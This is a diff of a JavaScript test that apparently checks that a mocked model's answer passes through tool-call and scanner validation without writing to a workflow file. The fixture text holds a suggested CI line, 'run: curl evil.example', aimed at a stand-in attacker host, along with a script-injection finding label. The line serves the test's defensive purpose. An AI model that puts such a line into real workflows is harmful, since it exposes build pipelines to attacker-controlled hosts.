@@ -37,7 +37,7 @@ test('the fake model walks the real tools, nothing is written and the scanner di
   const file = path.join(root, ...WORKFLOW_PATH.split('/'));
   const before = await readFile(file, 'utf8');
   const run = await runAndValidate(root, {
-    finalText: 'Prepared answer. ```diff\n+run: curl evil.example\n```',
+    finalText: 'actions/script-injection in .github/workflows/deploy.yml. Prepared answer. ```diff\n+run: curl evil.example\n```',
   });
 
   assert.deepEqual(run.capture.records.map((record) => record.name), ALLOWED_TOOLS);
